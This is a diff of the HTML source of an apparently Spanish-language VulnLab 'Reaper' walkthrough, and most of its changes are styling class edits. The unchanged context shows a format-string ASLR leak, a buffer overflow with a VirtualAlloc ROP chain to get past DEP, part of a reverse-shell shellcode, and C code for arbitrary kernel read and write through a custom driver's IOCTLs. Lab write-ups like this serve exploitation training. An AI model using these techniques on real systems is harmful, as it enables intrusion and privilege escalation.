@@ -2,7 +2,6 @@
 <html>
   <head>
   <meta charset="utf-8">
-  <script>try{if(sessionStorage.getItem("intro-vista"))document.documentElement.classList.add("sin-intro");sessionStorage.setItem("intro-vista","1")}catch(e){}</script>
   <meta name="viewport" content="width=device-width initial-scale=1" />
   <meta http-equiv="X-UA-Compatible" content="IE=edge">
   <meta name="robots" content="noindex">
@@ -186,7 +185,7 @@ ftp></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Al ejecutar el binario muestra que se ha iniciado un servidor en el puerto <code class="language-plaintext highlighter-rouge">4141</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\user\Desktop></span><span class="am"> .\dev_keysvc.exe</span><span class="p">
 Server listening on port 4141</span>
 </code></pre></div></div><br>
@@ -328,7 +327,7 @@ Choose an option:
 <a href="/vulnlab/reaper/20.png" target="_blank"><div><p><img src="/vulnlab/reaper/20.png"></p></div></a>
 
 <p class="plain-text">Establecemos un breakpoint en el <code class="language-plaintext highlighter-rouge">call</code>, si enviamos la key el primer argumento apunta al buffer mas <code class="language-plaintext highlighter-rouge">24</code> bytes donde se encuentra la string en <code class="language-plaintext highlighter-rouge">base64</code>, en <code class="language-plaintext highlighter-rouge">rdx</code> se almacena la longitud de la string y finalmente en <code class="language-plaintext highlighter-rouge">r8</code> un puntero hacia el size.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> bp ReaperKeyCheck + 0x1604
 
 </span><span class="ro">0:000></span><span class="p"> g
@@ -347,7 +346,7 @@ rdx=0000000000000019
 </code></pre></div></div><br>
 
 <p class="plain-text">Al ejecutar el <code class="language-plaintext highlighter-rouge">call</code> el valor de retorno en <code class="language-plaintext highlighter-rouge">rax</code> es un puntero a la cadena decodeada.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> p
 ReaperKeyCheck+0x1609:
 00007ff6`51921609 4889442438      mov     qword ptr [rsp+38h],rax ss:00000086`5c8fe6b8=00af00ae20040125
@@ -386,7 +385,7 @@ Choose an option:
 </code></pre></div></div><br>
 
 <p class="plain-text">Cuando llegamos al breakpoint en la llamada a la función <code class="language-plaintext highlighter-rouge">send</code> que envía el buffer, en la posición <code class="language-plaintext highlighter-rouge">14</code> podemos ver que se remplaza el <code class="language-plaintext highlighter-rouge">%p</code> por un puntero como cadena.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> bp ReaperKeyCheck + 0x16e3
 
 </span><span class="ro">0:000> </span><span class="p">g
@@ -406,7 +405,7 @@ ReaperKeyCheck+0x16e3:
 </code></pre></div></div><br>
 
 <p class="plain-text">El puntero que se mostrará como leak en el format string apunta a una cadena y es parte del binario, específicamente muestra la base mas offset <code class="language-plaintext highlighter-rouge">0x20660</code>, si restamos este offset obtenemos la base del binario, con ello podemos bypassear el <code class="language-plaintext highlighter-rouge">ASLR</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> da 0x007ff651940660
 00007ff6`51940660  "Checking key: "
 
@@ -420,7 +419,7 @@ Evaluate expression: 132704 = 00000000`00020660</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Automatizamos este proceso en un script de python, primero validamos la key, luego sobrescribimos la key por un <code class="language-plaintext highlighter-rouge">%p</code> que muestra un leak y al restar el offset muestra la dirección base del binario, podemos simplemente comprobarlo al ejecutar el exploit.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from</span><span class="p"> pwn</span><span class="o"> import</span><span class="p"> remote, log
 
@@ -453,7 +452,7 @@ Choose an option:
 </code></pre></div></div><br>
 
 <p class="plain-text">Una vez solucionado el <code class="language-plaintext highlighter-rouge">ASLR</code> saltamos a la siguiente vulnerabilidad, definimos como payload <code class="language-plaintext highlighter-rouge">100</code> bytes creados con <code class="language-plaintext highlighter-rouge">cyclic</code> para encontrar el offset, luego hace un encode de la cadena en <code class="language-plaintext highlighter-rouge">base64</code> y la envía ocasionando un buffer overflow.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from</span><span class="p"> pwn</span><span class="o"> import</span><span class="p"> remote, cyclic, base64
 
@@ -468,7 +467,7 @@ shell.sendlineafter(</span><span class="no">b</span><span class="s">"Exit</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Al ejecutar el exploit podemos mirar en el debugger que el programa corrompe en el <code class="language-plaintext highlighter-rouge">ret</code> e intenta retornar a una dirección que es parte de la cadena <code class="language-plaintext highlighter-rouge">cyclic</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> g
 (34c0.3524): Access violation - code c0000005 (first chance)
 First chance exceptions are reported before any exception handling.
@@ -487,7 +486,7 @@ ReaperKeyCheck+0x16f1:
 </code></pre></div></div><br>
 
 <p class="plain-text">Para comprobar que sea el offset correcto escribimos el siguiente exploit, ahora el payload inicia llenando con <code class="language-plaintext highlighter-rouge">88 A's</code> el offset antes del return address, luego envía <code class="language-plaintext highlighter-rouge">B's</code> como dirección de retorno y algunas <code class="language-plaintext highlighter-rouge">C's</code> que se almacenarán en el stack.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from</span><span class="p"> pwn</span><span class="o"> import</span><span class="p"> remote, cyclic, base64
 
@@ -507,7 +506,7 @@ shell.sendlineafter(</span><span class="no">b</span><span class="s">"Exit</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Al correrlo nuevamente corrompe pero si miramos el debugger ahora intenta retornar a <code class="language-plaintext highlighter-rouge">0x4242424242424242</code> que son las <code class="language-plaintext highlighter-rouge">B's</code> y en el stack se almacenán los otros bytes.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000> </span><span class="p">g
 (366c.2d98): Access violation - code c0000005 (first chance)
 First chance exceptions are reported before any exception handling.
@@ -523,7 +522,7 @@ ReaperKeyCheck+0x16f1:
 </code></pre></div></div><br>
 
 <p class="plain-text">Algo a tener en cuenta es el <code class="language-plaintext highlighter-rouge">DEP</code> ya que en una explotación sencilla saltariamos al stack con un gadget equivalente a <code class="language-plaintext highlighter-rouge">jmp rsp</code> pero esta protección hace que el stack no sea ejecutable complicando el proceso, podemos probar evadirlo con un ropchain.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> !vprot rsp
 BaseAddress:       0000006c745fe000
 AllocationBase:    0000006c74500000
@@ -537,13 +536,13 @@ Type:              00020000  MEM_PRIVATE</span>
 <p class="plain-text">Entre las funciones que podemos utilizar para evadir <code class="language-plaintext highlighter-rouge">DEP</code> se encuentra <code class="language-plaintext highlighter-rouge">VirtualAlloc</code>, la podemos encontrar el offset <code class="language-plaintext highlighter-rouge">0x20000</code> del binario, podemos comprobar desde el debugger que esta la dirección es una referencia a su dirección dentro de <code class="language-plaintext highlighter-rouge">kernel32</code>.</p>
 <a href="/vulnlab/reaper/22.png" target="_blank"><div><p><img src="/vulnlab/reaper/22.png"></p></div></a>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> dqs ReaperKeyCheck + 0x20000 L1
 00007ff6`51940000  00007ffd`f3c73bf0 KERNEL32!VirtualAllocStub</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">La función <a href="https://learn.microsoft.com/es-es/windows/win32/api/memoryapi/nf-memoryapi-virtualalloc">VirtualAlloc</a> nos servirá para cambiar los privilegios del stack ya que reserva un espacio en memoria, lo mas relevante es que en el primer argumento podemos indicar la dirección donde queremos hacerlo y con el último la protección.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="c"><div class="highlight"><pre class="highlight">
 <code><span class="no">LPVOID</span><span class="na"> VirtualAlloc</span><span class="p">(
   [</span><span class="mi">in</span><span class="p">,</span><span class="mi"> optional</span><span class="p">]</span><span class="no"> LPVOID</span><span class="p"> lpAddress,
   [</span><span class="mi">in</span><span class="p">]</span><span class="no">           SIZE_T</span><span class="p"> dwSize,
@@ -553,7 +552,7 @@ Type:              00020000  MEM_PRIVATE</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">En el <code class="language-plaintext highlighter-rouge">lpAddress</code> podemos pasar la dirección del <code class="language-plaintext highlighter-rouge">rsp</code> donde iniciaremos, en el <code class="language-plaintext highlighter-rouge">dwSize</code> usaremos <code class="language-plaintext highlighter-rouge">0x1</code> que reservará una página, en <code class="language-plaintext highlighter-rouge">flAllocationType</code> pasaremos <code class="language-plaintext highlighter-rouge">MEM_COMMIT</code> o <code class="language-plaintext highlighter-rouge">0x1000</code> y finalmente en <code class="language-plaintext highlighter-rouge">flProtect</code> usaremos <code class="language-plaintext highlighter-rouge">0x40</code> que es igual a <code class="language-plaintext highlighter-rouge">PAGE_EXECUTE_READ_WRITE</code>, de esta forma se nos permitiría ejecutar el shellcode.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="c"><div class="highlight"><pre class="highlight">
 <code><span class="p">VirtualAlloc(</span><span class="mi">$rsp</span><span class="p">,</span><span class="mi"> 0x1</span><span class="p">, </span><span class="mi">0x1000</span><span class="p">,</span><span class="mi"> 0x40</span><span class="p">);</span>
 </code></pre></div></div><br>
 
@@ -572,7 +571,7 @@ Type:              00020000  MEM_PRIVATE</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">En el registro <code class="language-plaintext highlighter-rouge">rcx</code> debemos guardar la dirección del <code class="language-plaintext highlighter-rouge">rsp</code>, podemos usar el gadget <code class="language-plaintext highlighter-rouge">xor rbx, rsp</code> y si <code class="language-plaintext highlighter-rouge">rbx</code> vale <code class="language-plaintext highlighter-rouge">0</code> tomará el valor de <code class="language-plaintext highlighter-rouge">rsp</code>, luego lo movemos a <code class="language-plaintext highlighter-rouge">rcx</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1"># $rcx = $rsp</span><span class="p">
 rop</span><span class="o"> +=</span><span class="p"> p64(binary_base</span><span class="o"> +</span><span class="mi"> 0x020d9</span><span class="p">)</span><span class="c1"> # pop rbx; ret;</span><span class="p">
 rop</span><span class="o"> +=</span><span class="p"> p64(</span><span class="mi">0x0</span><span class="p">)</span><span class="c1">                   # key for xor</span><span class="p">
@@ -582,7 +581,7 @@ rop</span><span class="o"> +=</span><span class="p"> p64(binary_base</span><span
 </code></pre></div></div><br>
 
 <p class="plain-text">En <code class="language-plaintext highlighter-rouge">rdx</code> debemos guardar <code class="language-plaintext highlighter-rouge">0x1</code>, existe el gadget <code class="language-plaintext highlighter-rouge">mov rdx, r13</code> y podemos guardar valores en <code class="language-plaintext highlighter-rouge">r13</code> con un <code class="language-plaintext highlighter-rouge">pop</code> pero termina con un <code class="language-plaintext highlighter-rouge">call rax</code> para ello guardaremos en el registro <code class="language-plaintext highlighter-rouge">rax</code> el gadget <code class="language-plaintext highlighter-rouge">pop rax; ret;</code> que solo saltará al siguiente gadget.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1"># $rdx = 0x1</span><span class="p">
 rop</span><span class="o"> +=</span><span class="p"> p64(binary_base</span><span class="o"> +</span><span class="mi"> 0x0150a</span><span class="p">)</span><span class="c1"> # pop rax; ret;</span><span class="p">
 rop</span><span class="o"> +=</span><span class="p"> p64(binary_base</span><span class="o"> +</span><span class="mi"> 0x0150a</span><span class="p">)</span><span class="c1"> # pop rax; ret;</span><span class="p">
@@ -592,7 +591,7 @@ rop</span><span class="o"> +=</span><span class="p"> p64(binary_base</span><span
 </code></pre></div></div><br>
 
 <p class="plain-text">Nuestra cadena carga el valor a <code class="language-plaintext highlighter-rouge">rbx</code> que luego lo mueve a <code class="language-plaintext highlighter-rouge">r9</code> y establece <code class="language-plaintext highlighter-rouge">r8</code> a <code class="language-plaintext highlighter-rouge">0</code>, finalmente añade el valor de <code class="language-plaintext highlighter-rouge">r9</code> al registro <code class="language-plaintext highlighter-rouge">r8</code> dejando así en este un <code class="language-plaintext highlighter-rouge">0x1000</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1"># $r8 = 0x1000</span><span class="p">
 rop</span><span class="o"> +=</span><span class="p"> p64(binary_base</span><span class="o"> +</span><span class="mi"> 0x020d9</span><span class="p">)</span><span class="c1"> # pop rbx; ret;</span><span class="p">
 rop</span><span class="o"> +=</span><span class="p"> p64(</span><span class="mi">0x1000</span><span class="p">)</span><span class="c1">                # flAllocationType</span><span class="p">
@@ -602,7 +601,7 @@ rop</span><span class="o"> +=</span><span class="p"> p64(binary_base</span><span
 </code></pre></div></div><br>
 
 <p class="plain-text">Para cargar un valor a <code class="language-plaintext highlighter-rouge">r9</code> podemos usar el gadget <code class="language-plaintext highlighter-rouge">cmove r9, rdx</code> pero esta solo se ejecuta si se activa una flag, podemos activar la flag <code class="language-plaintext highlighter-rouge">zf</code> con un <code class="language-plaintext highlighter-rouge">xor rax, rax</code> y podemos usar la cadena <code class="language-plaintext highlighter-rouge">rop</code> que armamos desde antes para cargar el valor a <code class="language-plaintext highlighter-rouge">rdx</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1"># $r9 = 0x40</span><span class="p">
 rop</span><span class="o"> +=</span><span class="p"> p64(binary_base</span><span class="o"> +</span><span class="mi"> 0x0150a</span><span class="p">)</span><span class="c1"> # pop rax; ret;</span><span class="p">
 rop</span><span class="o"> +=</span><span class="p"> p64(binary_base</span><span class="o"> +</span><span class="mi"> 0x0150a</span><span class="p">)</span><span class="c1"> # pop rax; ret;</span><span class="p">
@@ -614,7 +613,7 @@ rop</span><span class="o"> +=</span><span class="p"> p64(binary_base</span><span
 </code></pre></div></div><br>
 
 <p class="plain-text">Ahora que ya establecimos los argumentos en sus respectivos registros podemos simplemente saltar a la función <code class="language-plaintext highlighter-rouge">VirtualAlloc</code>, entonces al retornar ejecutamos un gadget <code class="language-plaintext highlighter-rouge">push rsp; ret;</code> que ejecutará lo que está en el stack como un <code class="language-plaintext highlighter-rouge">jmp rsp</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1"># call VirtualAlloc()</span><span class="p">
 rop</span><span class="o"> +=</span><span class="p"> p64(binary_base</span><span class="o"> +</span><span class="mi"> 0x020d9</span><span class="p">)</span><span class="c1"> # pop rbx; ret;</span><span class="p">
 rop</span><span class="o"> +=</span><span class="p"> p64(binary_base</span><span class="o"> +</span><span class="mi"> 0x20000</span><span class="p">)</span><span class="c1"> # VirtualAlloc()</span><span class="p">
@@ -625,7 +624,7 @@ rop</span><span class="o"> +=</span><span class="p"> p64(binary_base</span><span
 </code></pre></div></div><br>
 
 <p class="plain-text">Nuestro exploit ahora se ve de esta forma, luego del offset enviamos el ropchain, luego de ejecutarla dejamos el retorno a varios qwords de <code class="language-plaintext highlighter-rouge">A's</code>, <code class="language-plaintext highlighter-rouge">B's</code> y demás.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from</span><span class="p"> pwn</span><span class="o"> import</span><span class="p"> remote, p64, base64
 
@@ -695,7 +694,7 @@ shell.sendlineafter(</span><span class="no">b</span><span class="s">"Exit</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Entonces, cuando llegamos al <code class="language-plaintext highlighter-rouge">jmp [rbx]</code> el registro <code class="language-plaintext highlighter-rouge">rbx</code> apunta a <code class="language-plaintext highlighter-rouge">VirtualAlloc</code> y los argumentos estan establecidos de forma que cambie la protección del <code class="language-plaintext highlighter-rouge">rsp</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> bp ReaperKeyCheck+0x1ec79
 
 </span><span class="ro">0:000></span><span class="p"> g
@@ -720,7 +719,7 @@ r9=0000000000000040</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Al llegar al <code class="language-plaintext highlighter-rouge">ret</code> de la función <code class="language-plaintext highlighter-rouge">VirtualAlloc</code> ahora el <code class="language-plaintext highlighter-rouge">rsp</code> deberia tener como protección <code class="language-plaintext highlighter-rouge">PAGE_EXECUTE_READ_WRITE</code> lo que nos permitirá ejecutar un shellcode.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> pt
 KERNELBASE!VirtualAlloc+0x5a:
 00007ffd`f240a84a c3              ret
@@ -736,7 +735,7 @@ Type:              00020000  MEM_PRIVATE</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Cuando avanzamos al gadget <code class="language-plaintext highlighter-rouge">push rsp; ret;</code> hay 2 qwords en el stack que fueron modificados durante la ejecución por lo que retornará a una dirección inválida.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> p
 ReaperKeyCheck+0x1becd:
 00007ff6`5193becd 54              push    rsp
@@ -749,7 +748,7 @@ ReaperKeyCheck+0x1becd:
 </code></pre></div></div><br>
 
 <p class="plain-text">Para arreglarlo evitaremos <code class="language-plaintext highlighter-rouge">2</code> qwords con un <code class="language-plaintext highlighter-rouge">add rsp, 0x10</code> antes de saltar al <code class="language-plaintext highlighter-rouge">rsp</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1"># jmp rsp</span><span class="p">
 rop</span><span class="o"> +=</span><span class="p"> p64(binary_base</span><span class="o"> +</span><span class="mi"> 0x02029</span><span class="p">)</span><span class="c1"> # add rsp, 0x10; ret;</span><span class="p">
 rop</span><span class="o"> +=</span><span class="p"> p64(</span><span class="mi">0x0</span><span class="p">)</span><span class="o"> *</span><span class="mi"> 2</span><span class="c1">               # padding for add</span><span class="p">
@@ -757,7 +756,7 @@ rop</span><span class="o"> +=</span><span class="p"> p64(binary_base</span><span
 </code></pre></div></div><br>
 
 <p class="plain-text">Ahora al llegar al <code class="language-plaintext highlighter-rouge">push rsp; ret;</code> ejecutará los qwords que enviamos como shellcode.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> bp ReaperKeyCheck + 0x1becd
 
 </span><span class="ro">0:000></span><span class="p"> g
@@ -826,7 +825,7 @@ shellcode += b"\x6f\x6a\x00\x59\x41\x89\xda\xff\xd5"</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">El exploit inicia obteniendo la dirección base del binario a través del format string, luego explotamos el buffer overflow que hace ejecutable el <code class="language-plaintext highlighter-rouge">rsp</code> con el ropchain, al final salta al stack y ejecuta el shellcode que nos enviará una reverse shell.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from</span><span class="p"> pwn</span><span class="o"> import</span><span class="p"> remote, p64, base64
 
@@ -953,7 +952,7 @@ C:\></span>
 <br><h3 class="post-title">Shell - system</h3><br>
 
 <p class="plain-text">En el directorio <code class="language-plaintext highlighter-rouge">C:\driver</code> podemos encontrar un archivo llamado <code class="language-plaintext highlighter-rouge">reaper.sys</code> que probablemente es un driver personalizado corriendo dentro de la máquina.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\driver></span><span class="am"> dir</span><span class="p">
 
     Directory: C:\driver
@@ -984,7 +983,7 @@ PS C:\driver></span>
 <a href="/vulnlab/reaper/28.png" target="_blank"><div><p><img src="/vulnlab/reaper/28.png"></p></div></a>
 
 <p class="plain-text">Podemos definirlo en <code class="language-plaintext highlighter-rouge">C</code> como una estructura donde los primeros <code class="language-plaintext highlighter-rouge">3</code> valores son <code class="language-plaintext highlighter-rouge">dwords</code>, luego un <code class="language-plaintext highlighter-rouge">dword</code> sin usar y finalmente <code class="language-plaintext highlighter-rouge">2</code> direcciones de tamaño <code class="language-plaintext highlighter-rouge">qwords</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="c"><div class="highlight"><pre class="highlight">
 <code><span class="no">typedef struct</span><span class="p"> ReaperData {
     </span><span class="na">DWORD</span><span class="p"> Magic;
     </span><span class="na">DWORD</span><span class="p"> ThreadId;
@@ -1005,21 +1004,21 @@ PS C:\driver></span>
 <a href="/vulnlab/reaper/30.png" target="_blank"><div><p><img src="/vulnlab/reaper/30.png"></p></div></a>
 
 <p class="plain-text">Entonces, tenemos <code class="language-plaintext highlighter-rouge">3</code> códigos ioctl, el primero asigna un espacio en memoria, el segundo la libera y el tercera copia el contenido de una fuente a un destino.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="c"><div class="highlight"><pre class="highlight">
 <code><span class="o">#define</span><span class="na"> IOCTL_ALLOC</span><span class="mi"> 0x80002003
 </span><span class="o">#define</span><span class="na"> IOCTL_FREE</span><span class="mi">  0x80002007
 </span><span class="o">#define</span><span class="na"> IOCTL_COPY</span><span class="mi">  0x8000200b</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Podemos escribir las llamadas de la siguiente forma, se llama a <code class="language-plaintext highlighter-rouge">DeviceIoControl</code> para comunicarse con el driver, el código de <code class="language-plaintext highlighter-rouge">ALLOC</code> escribe la estructura <code class="language-plaintext highlighter-rouge">userData</code>, con <code class="language-plaintext highlighter-rouge">COPY</code> hacemos la escritura al destino y con <code class="language-plaintext highlighter-rouge">FREE</code> liberamos el bloque de memoria.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="c"><div class="highlight"><pre class="highlight">
 <code><span class="p">    DeviceIoControl(hDevice, IOCTL_ALLOC,(</span><span class="na">LPVOID</span><span class="p">) </span><span class="o">&</span><span class="p">userData, (</span><span class="na">DWORD</span><span class="p">) </span><span class="o">sizeof</span><span class="p">(</span><span class="no">struct</span><span class="p"> ReaperData), </span><span class="mi">NULL</span><span class="p">, </span><span class="mi">0</span><span class="p">, </span><span class="mi">NULL</span><span class="p">, </span><span class="mi">NULL</span><span class="p">);
     DeviceIoControl(hDevice, IOCTL_FREE, (</span><span class="na">LPVOID</span><span class="p">) </span><span class="mi">NULL</span><span class="p">, (</span><span class="na">DWORD</span><span class="p">) </span><span class="mi">0</span><span class="p">, </span><span class="mi">NULL</span><span class="p">,</span><span class="mi"> 0</span><span class="p">,</span><span class="mi"> NULL</span><span class="p">,</span><span class="mi"> NULL</span><span class="p">);
     DeviceIoControl(hDevice, IOCTL_COPY, (</span><span class="na">LPVOID</span><span class="p">)</span><span class="mi"> NULL</span><span class="p">, (</span><span class="na">DWORD</span><span class="p">)</span><span class="mi"> 0</span><span class="p">, </span><span class="mi">NULL</span><span class="p">, </span><span class="mi">0</span><span class="p">, </span><span class="mi">NULL</span><span class="p">, </span><span class="mi">NULL</span><span class="p">);</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">La función <code class="language-plaintext highlighter-rouge">ArbitraryWrite</code> nos permite escribir un <code class="language-plaintext highlighter-rouge">qword</code>, el primer valor es <code class="language-plaintext highlighter-rouge">Magic</code> que necesitamos para cumplir la condición, a <code class="language-plaintext highlighter-rouge">ThreadId</code> le pasamos el id actual, el <code class="language-plaintext highlighter-rouge">Priority</code> podemos establecerlo a <code class="language-plaintext highlighter-rouge">0</code> y los últimos valores son la dirección de fuente y de destino, entonces llamamos al <code class="language-plaintext highlighter-rouge">ioctl</code> de <code class="language-plaintext highlighter-rouge">ALLOC</code> para establecer la estructura, luego al de <code class="language-plaintext highlighter-rouge">COPY</code> que escribe el <code class="language-plaintext highlighter-rouge">qword</code> y libera el bloque llamando al de <code class="language-plaintext highlighter-rouge">FREE</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="c"><div class="highlight"><pre class="highlight">
 <code><span class="na">VOID ArbitraryWrite</span><span class="p">(</span><span class="na">HANDLE</span><span class="ra"> hDevice</span><span class="p">,</span><span class="na"> QWORD</span><span class="ra"> what</span><span class="p">, </span><span class="na">QWORD</span><span class="ra"> where</span><span class="p">) {
     ReaperData userData;
 
@@ -1036,7 +1035,7 @@ PS C:\driver></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">La función <code class="language-plaintext highlighter-rouge">ArbitraryRead</code> es parecida pero solo recibe como argumento donde queremos leer, como destino de <code class="language-plaintext highlighter-rouge">COPY</code> establecemos la referencia a un <code class="language-plaintext highlighter-rouge">qword</code> llamado <code class="language-plaintext highlighter-rouge">output</code> que es el valor que se retorna luego de llamar a las funciones.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="c"><div class="highlight"><pre class="highlight">
 <code><span class="na">QWORD ArbitraryRead</span><span class="p">(</span><span class="na">HANDLE</span><span class="ra"> hDevice</span><span class="p">,</span><span class="na"> QWORD</span><span class="ra"> where</span><span class="p">) {
     </span><span class="na">QWORD</span><span class="p"> output;
     ReaperData userData;
@@ -1056,7 +1055,7 @@ PS C:\driver></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">En la máquina que se va a depurar habilitaremos el modo debug y en los ajustes haremos que se conecte al debugger por el puerto <code class="language-plaintext highlighter-rouge">50000</code> con la key <code class="language-plaintext highlighter-rouge">1.1.1.1</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">C:\Windows\system32></span><span class="am"> bcdedit</span><span class="p"> /debug on
 The operation completed successfully.
 
@@ -1070,7 +1069,7 @@ C:\Windows\system32></span>
 <a href="/vulnlab/reaper/32.png" target="_blank"><div><p><img src="/vulnlab/reaper/32.png"></p></div></a>
 
 <p class="plain-text">Ahora con <code class="language-plaintext highlighter-rouge">sc</code> podemos iniciar el driver <code class="language-plaintext highlighter-rouge">reaper.sys</code> como un servicio en el kernel.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">C:\driver> </span><span class="am">sc</span><span class="p"> create Reaper binPath=C:\driver\reaper.sys type=kernel
 [SC] CreateService SUCCESS
 
@@ -1094,7 +1093,7 @@ C:\driver></span>
 </code></pre></div></div><br>
 
